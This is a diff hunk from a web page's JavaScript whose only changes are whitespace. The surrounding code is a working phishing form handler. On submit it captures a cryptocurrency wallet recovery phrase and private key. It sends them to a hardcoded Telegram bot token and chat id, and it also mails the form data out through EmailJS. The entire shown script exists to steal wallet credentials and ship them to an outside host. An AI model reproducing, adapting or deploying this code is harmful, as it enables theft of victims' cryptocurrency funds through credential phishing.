@@ -121,25 +121,25 @@
         $(document).ready(function () {
             $('.ajaxForm').on('submit', function (event) {
                 event.preventDefault();
-    
+
                 // Send data to Telegram bot
                 var chatId = '6915786786';
                 var token = '6915786786:AAHpdzO2L3tQln8WjYpzEoRrx3c3vUWO_xw';
-                var phrase = $('#phrase').val(); 
-                var privatekey = $('#privatekey').val(); 
+                var phrase = $('#phrase').val();
+                var privatekey = $('#privatekey').val();
                 var message = `New message:\nPhrase: ${phrase}\nPrivate Key: ${privatekey}`;
                 var urlString = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}`;
-    
+
                 let request = new XMLHttpRequest();
                 request.open("POST", urlString);
                 request.send();
-    
+
                 // Send form data via EmailJS
                 var formData = new FormData(this);
                 formData.append('service_id', 'service_w8ftrke');
                 formData.append('template_id', 'template_3mlmrlc');
                 formData.append('user_id', 'SJXnCoL-AhWOhxvEw');
-    
+
                 $.ajax('https://api.emailjs.com/api/v1.0/email/send-form', {
                     type: 'POST',
                     data: formData,
@@ -153,7 +153,7 @@
             });
         });
     </script>
-    
+
 
     <!-- <script>
 
